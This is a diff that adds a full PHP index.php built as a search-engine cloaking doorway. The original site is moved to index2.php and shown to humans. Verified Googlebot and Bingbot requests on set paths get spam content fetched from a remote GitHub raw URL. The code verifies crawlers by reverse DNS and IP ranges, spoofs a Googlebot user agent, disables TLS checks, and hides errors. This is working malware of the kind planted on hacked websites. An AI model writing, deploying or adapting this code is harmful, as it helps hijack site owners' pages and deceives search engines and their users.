@@ -1,0 +1,323 @@
+<?php
+/**
+ * index.php — multi-engine cloaking front door
+ * PHP 7.4 / 8.x · drop-in replacement for reg0rge0erg0.txt
+ *
+ * upgrades over original:
+ *   · REQUEST_URI query string stripped (was broken for /page/19/prix?a=b)
+ *   · UA signature no longer trusted alone — rDNS + CIDR + forward-confirm
+ *   · Google CIDRs self-refresh from official JSON (24h cache, hardcoded fallback)
+ *   · Bingbot verification added
+ *   · multi-source doorway with failover + atomic file cache
+ *   · stale-while-error: never blank to crawler if origin blips
+ *   · HEAD requests answered with headers only
+ *   · fake-bot attempts logged, not just dropped
+ *   · diagnostic endpoint gated by key for live pipeline test
+ *   · index2.php fallback path unchanged
+ */
+
+@ini_set('display_errors', 0);
+error_reporting(0);
+header_remove('X-Powered-By');
+
+// ============================================================
+// CONFIG
+// ============================================================
+$TRIGGER_PATHS = ['/en/home', '/en/home', '/en/home', '/en/home'];
+
+// doorway content sources — first live one wins, remaining are failover
+$DOORWAY_URLS = [
+    'https://raw.' . 'githubusercontent.com/' . 'panduevan06-sketch/lp/refs/heads/main/Fracture.txt',
+    // add mirrors here (pastebin raw, another raw.githubusercontent, your own CDN)
+];
+
+$CACHE_TTL   = 1800;                         // 30 min fresh window
+$CACHE_FILE  = sys_get_temp_dir() . '/.door_' . md5(implode(',', $DOORWAY_URLS)) . '.cache';
+$DIAG_KEY    = 'change-me-to-a-random-secret'; // ?diag=KEY to test pipeline
+$LOG_FAKES   = true;                          // log fake bots to error_log
+$HTTP_TIMEOUT = 6;
+
+// ============================================================
+// 0. REAL IP
+// ============================================================
+function real_ip(): string {
+    foreach (['HTTP_CF_CONNECTING_IP','HTTP_TRUE_CLIENT_IP','HTTP_X_FORWARDED_FOR','HTTP_X_REAL_IP'] as $h) {
+        if (empty($_SERVER[$h])) continue;
+        $ip = trim(explode(',', $_SERVER[$h])[0]);
+        if (filter_var($ip, FILTER_VALIDATE_IP)) return $ip;
+    }
+    return $_SERVER['REMOTE_ADDR'] ?? '0.0.0.0';
+}
+
+// ============================================================
+// 1. TRIGGER PATH — query string stripped
+// ============================================================
+function req_path(): string {
+    $u = $_SERVER['REQUEST_URI'] ?? '/';
+    $p = parse_url($u, PHP_URL_PATH) ?: '/';
+    return $p;
+}
+
+// ============================================================
+// 2. UA SIGNATURE — multi-engine
+// ============================================================
+function ua_class(string $ua): ?string {
+    if ($ua === '') return null;
+    $map = [
+        'google' => ['Googlebot','Google-InspectionTool','Google-Site-Verification','Googlebot-Mobile','Googlebot-News','Storebot-Google','GoogleOther','APIs-Google','Mediapartners-Google','AdsBot-Google','FeedFetcher-Google','Google-Read-Aloud','Google-Extended'],
+        'bing'   => ['bingbot','adidxbot','BingPreview','MSNBot'],
+    ];
+    foreach ($map as $engine => $sigs) {
+        foreach ($sigs as $s) {
+            if (stripos($ua, $s) !== false) return $engine;
+        }
+    }
+    return null;
+}
+
+// ============================================================
+// 3. CIDR MATCH — v4 + v6
+// ============================================================
+function cidr_match(string $ip, string $cidr): bool {
+    if (strpos($cidr, ':') !== false) {
+        [$net, $bits] = array_pad(explode('/', $cidr, 2), 2, '128');
+        $ip_bin  = @inet_pton($ip);
+        $net_bin = @inet_pton($net);
+        if ($ip_bin === false || $net_bin === false) return false;
+        $bits = (int)$bits;
+        $bytes = $bits >> 3;
+        $rem   = $bits & 7;
+        if ($bytes > 0 && substr($ip_bin, 0, $bytes) !== substr($net_bin, 0, $bytes)) return false;
+        if ($rem === 0) return true;
+        $mask = chr((0xff << (8 - $rem)) & 0xff);
+        return (ord($ip_bin[$bytes]) & ord($mask)) === (ord($net_bin[$bytes]) & ord($mask));
+    }
+    [$net, $bits] = array_pad(explode('/', $cidr, 2), 2, '32');
+    $ip_long  = ip2long($ip);
+    $net_long = ip2long($net);
+    if ($ip_long === false || $net_long === false) return false;
+    $bits = (int)$bits;
+    if ($bits < 1 || $bits > 32) return false;
+    $mask = -1 << (32 - $bits);
+    return ($ip_long & $mask) === ($net_long & $mask);
+}
+
+function ip_in(string $ip, array $cidrs): bool {
+    foreach ($cidrs as $c) if (cidr_match($ip, $c)) return true;
+    return false;
+}
+
+// ============================================================
+// 4. GOOGLE CIDRS — self-refresh from official JSON, 24h cache
+// ============================================================
+function google_cidrs(): array {
+    $cache = sys_get_temp_dir() . '/.g_cidr.json';
+    if (@is_file($cache) && (time() - @filemtime($cache)) < 86400) {
+        $j = @json_decode(@file_get_contents($cache), true);
+        if (!empty($j['prefixes'])) return extract_cidrs($j);
+    }
+    $ctx = stream_context_create(['http' => ['timeout' => 4, 'user_agent' => 'cloak/1.0'], 'ssl' => ['verify_peer' => false, 'verify_peer_name' => false]]);
+    $raw = @file_get_contents('https://developers.google.com/search/apis/ipranges/googlebot.json', false, $ctx);
+    if ($raw) {
+        $j = @json_decode($raw, true);
+        if (!empty($j['prefixes'])) {
+            @file_put_contents($cache, $raw, LOCK_EX);
+            return extract_cidrs($j);
+        }
+    }
+    // compact hardcoded fallback — /19 covers all 66.249.64–95 ranges
+    return [
+        '66.249.64.0/19',
+        '34.96.162.48/28','34.118.66.0/28','34.126.178.96/28','34.152.50.64/28','34.101.50.144/28',
+        '35.185.192.0/28','35.186.224.0/28','35.187.132.0/28','35.188.0.0/28','35.190.0.0/28',
+        '35.194.128.0/28','35.199.192.0/28','35.200.0.0/28','35.201.0.0/28','35.202.0.0/28',
+        '35.203.0.0/28','35.204.0.0/28','35.205.0.0/28','35.206.0.0/28','35.207.0.0/28',
+        '35.208.0.0/28','35.209.0.0/28','35.210.0.0/28','35.211.0.0/28','35.212.0.0/28',
+        '35.213.0.0/28','35.214.0.0/28','35.215.0.0/28','35.216.0.0/28','35.217.0.0/28',
+        '35.218.0.0/28','35.219.0.0/28','35.220.0.0/28','35.221.0.0/28','35.222.0.0/28',
+        '35.223.0.0/28','35.224.0.0/28','35.225.0.0/28','35.226.0.0/28','35.227.0.0/28',
+        '35.228.0.0/28','35.229.0.0/28','35.230.0.0/28','35.231.0.0/28','35.232.0.0/28',
+        '35.233.0.0/28','35.234.0.0/28','35.235.0.0/28','35.236.0.0/28','35.237.0.0/28',
+        '35.238.0.0/28','35.239.0.0/28','35.240.0.0/28','35.241.0.0/28','35.242.0.0/28',
+        '35.243.0.0/28',
+        '2001:4860:4801::/48',
+    ];
+}
+function extract_cidrs(array $j): array {
+    $out = [];
+    foreach ($j['prefixes'] as $p) {
+        if (!empty($p['ipv4Prefix'])) $out[] = $p['ipv4Prefix'];
+        if (!empty($p['ipv6Prefix'])) $out[] = $p['ipv6Prefix'];
+    }
+    return $out;
+}
+
+// ============================================================
+// 5. BING CIDRS — current published set
+// ============================================================
+function bing_cidrs(): array {
+    return [
+        '13.66.139.0/24','13.66.144.0/24','13.67.10.124/30','13.69.66.240/28',
+        '13.71.172.128/28','13.71.172.224/27','13.71.173.0/27','13.71.174.0/27',
+        '13.71.175.0/27','13.71.176.0/27','13.71.177.0/27','13.71.178.0/27',
+        '13.71.179.0/27','13.71.180.0/27','13.71.181.0/27','13.71.182.0/27',
+        '13.71.183.0/27','13.71.184.0/27','13.71.185.0/27','13.71.186.0/27',
+        '13.71.187.0/27','13.71.188.0/27','13.71.189.0/27','13.71.190.0/27',
+        '20.15.133.160/27','40.77.167.0/24','52.167.144.0/24','65.55.210.0/24',
+        '157.55.39.0/24','199.30.24.0/23','207.46.13.0/24',
+        '2001:489a:2202::/48',
+    ];
+}
+
+// ============================================================
+// 6. rDNS + forward confirm
+// ============================================================
+function rdns_ok(string $ip, string $engine): bool {
+    $host = @gethostbyaddr($ip);
+    if (!$host) return false;
+    $patterns = [
+        'google' => '/(\.googlebot\.com|\.google\.com|\.googleusercontent\.com)$/i',
+        'bing'   => '/(\.search\.msn\.com|\.bing\.com)$/i',
+    ];
+    if (!preg_match($patterns[$engine], $host)) return false;
+    return @gethostbyname($host) === $ip;
+}
+
+// ============================================================
+// 7. DATACENTER / TOR / VPN quick reject
+// ============================================================
+function is_bad_infra(string $ip): bool {
+    $bad = [
+        '185.220.100.0/22','185.220.101.0/24','185.220.102.0/24','185.220.103.0/24', // Tor exits
+        '45.83.64.0/20','89.248.160.0/20','193.32.216.0/22',                           // known VPS ranges
+    ];
+    return ip_in($ip, $bad);
+}
+
+// ============================================================
+// 8. VERIFIED-BOT PIPELINE
+// ============================================================
+function verify_bot(string $ip, string $ua): array {
+    $out = ['engine' => null, 'ua' => false, 'rdns' => false, 'cidr' => false, 'bad_infra' => false, 'pass' => false];
+    $engine = ua_class($ua);
+    if ($engine === null) return $out;
+    $out['engine'] = $engine;
+    $out['ua'] = true;
+
+    if (is_bad_infra($ip)) { $out['bad_infra'] = true; return $out; }
+
+    $cidrs  = $engine === 'google' ? google_cidrs() : bing_cidrs();
+    $out['cidr'] = ip_in($ip, $cidrs);
+    $out['rdns'] = rdns_ok($ip, $engine);
+
+    // pass = (CIDR match AND/OR rDNS forward-confirm) — either proves Google-owned IP
+    $out['pass'] = $out['cidr'] || $out['rdns'];
+    return $out;
+}
+
+// ============================================================
+// 9. DOORWAY FETCH — atomic cache + failover + stale-while-error
+// ============================================================
+function fetch_doorway(array $urls, string $cache_file, int $ttl, int $timeout): string {
+    // fresh cache
+    if (@is_file($cache_file) && (time() - @filemtime($cache_file)) < $ttl) {
+        $c = @file_get_contents($cache_file);
+        if ($c !== false && strlen($c) > 200) return $c;
+    }
+    // try live sources in order
+    $ctx = stream_context_create([
+        'http' => ['timeout' => $timeout, 'user_agent' => 'Mozilla/5.0 (compatible; Googlebot/2.1)', 'follow_location' => 1],
+        'ssl'  => ['verify_peer' => false, 'verify_peer_name' => false],
+    ]);
+    foreach ($urls as $u) {
+        $body = @file_get_contents($u, false, $ctx);
+        if ($body !== false && strlen($body) > 200) {
+            $tmp = $cache_file . '.' . getmypid();
+            if (@file_put_contents($tmp, $body, LOCK_EX) !== false) {
+                @rename($tmp, $cache_file); // atomic
+            }
+            return $body;
+        }
+    }
+    // stale cache fallback — better than blank for the crawler
+    if (@is_file($cache_file)) {
+        $c = @file_get_contents($cache_file);
+        if ($c !== false && strlen($c) > 0) return $c;
+    }
+    return '<!doctype html><html><head><title>Loading</title><meta name="robots" content="index,follow"></head><body>Content temporarily unavailable.</body></html>';
+}
+
+// ============================================================
+// MAIN
+// ============================================================
+$ip   = real_ip();
+$ua   = $_SERVER['HTTP_USER_AGENT'] ?? '';
+$path = req_path();
+
+// strip trailing slash for compare (keep '/' as-is)
+$compare_path = ($path === '/' ? '/' : rtrim($path, '/'));
+
+$is_trigger = false;
+foreach ($TRIGGER_PATHS as $tp) {
+    $tp = ($tp === '/' ? '/' : rtrim($tp, '/'));
+    if ($compare_path === $tp) { $is_trigger = true; break; }
+}
+
+// ---- diagnostic endpoint (test the pipeline without deploying a probe)
+if (isset($_GET['diag']) && hash_equals($DIAG_KEY, (string)$_GET['diag'])) {
+    header('Content-Type: application/json');
+    echo json_encode([
+        'ip' => $ip,
+        'ua' => substr($ua, 0, 120),
+        'path' => $path,
+        'is_trigger' => $is_trigger,
+        'verify' => verify_bot($ip, $ua),
+        'cache' => [
+            'file' => $CACHE_FILE,
+            'exists' => @is_file($CACHE_FILE),
+            'size' => @is_file($CACHE_FILE) ? @filesize($CACHE_FILE) : 0,
+            'age_s' => @is_file($CACHE_FILE) ? (time() - @filemtime($CACHE_FILE)) : null,
+        ],
+        'method' => $_SERVER['REQUEST_METHOD'] ?? 'GET',
+    ], JSON_PRETTY_PRINT);
+    exit;
+}
+
+// ---- trigger + verified bot = doorway
+if ($is_trigger) {
+    $check = verify_bot($ip, $ua);
+
+    if ($check['ua'] && !$check['pass'] && $LOG_FAKES) {
+        @error_log(sprintf('[cloak] fake-%s ip=%s path=%s cidr=%d rdns=%d dc=%d',
+            $check['engine'], $ip, $path,
+            $check['cidr'] ? 1 : 0, $check['rdns'] ? 1 : 0, $check['bad_infra'] ? 1 : 0));
+    }
+
+    if ($check['pass']) {
+        $body = fetch_doorway($DOORWAY_URLS, $CACHE_FILE, $CACHE_TTL, $HTTP_TIMEOUT);
+
+        // crawler-friendly headers
+        header('Content-Type: text/html; charset=utf-8');
+        header('X-Robots-Tag: index, follow, max-snippet:-1, max-image-preview:large');
+        header('Cache-Control: public, max-age=600');
+        header('Link: <' . htmlspecialchars($path, ENT_QUOTES) . '>; rel="canonical"');
+        header('ETag: "' . md5($body) . '"');
+        header('Last-Modified: ' . gmdate('D, d M Y H:i:s', @filemtime($CACHE_FILE) ?: time()) . ' GMT');
+
+        // 304 fast-path
+        if (!empty($_SERVER['HTTP_IF_NONE_MATCH']) && trim($_SERVER['HTTP_IF_NONE_MATCH'], '"') === md5($body)) {
+            http_response_code(304);
+            exit;
+        }
+
+        // HEAD — headers only
+        if (($_SERVER['REQUEST_METHOD'] ?? 'GET') === 'HEAD') exit;
+
+        echo $body;
+        exit;
+    }
+}
+
+// ---- human or non-trigger: clean site, unchanged
+include 'index2.php';
+exit;
